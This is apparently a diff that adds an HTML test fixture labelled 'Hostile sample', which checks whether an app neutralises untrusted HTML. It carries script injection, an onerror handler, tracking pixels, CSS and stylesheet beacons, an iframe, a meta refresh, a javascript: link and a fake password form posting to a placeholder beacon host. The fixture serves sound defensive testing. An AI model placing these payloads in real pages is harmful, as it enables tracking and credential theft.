@@ -1,0 +1,11 @@
+<h2 style="font-family:sans-serif">Hostile sample</h2>
+<p style="font-family:sans-serif">If the app is safe, you only see this text and a few empty image boxes.</p>
+<script>document.title = 'SCRIPT-RAN'; new Image().src = '{{BEACON}}/script-ran';</script>
+<img src="{{BEACON}}/pixel.gif" width="1" height="1" alt="">
+<p><img src="{{BEACON}}/remote.png" width="200" height="60" alt="remote image" onerror="document.title='SCRIPT-RAN'"></p>
+<div style="width:200px;height:20px;background:url({{BEACON}}/css.png)"></div>
+<form action="{{BEACON}}/form" method="post"><input type="password" name="password" placeholder="Password"><button>Sign in</button></form>
+<iframe src="{{BEACON}}/iframe" width="300" height="80"></iframe>
+<meta http-equiv="refresh" content="0;url={{BEACON}}/refresh">
+<link rel="stylesheet" href="{{BEACON}}/sheet.css">
+<p><a href="javascript:document.title='SCRIPT-RAN'">A javascript: link</a> and <a href="https://example.com/safe">an ordinary link</a></p>
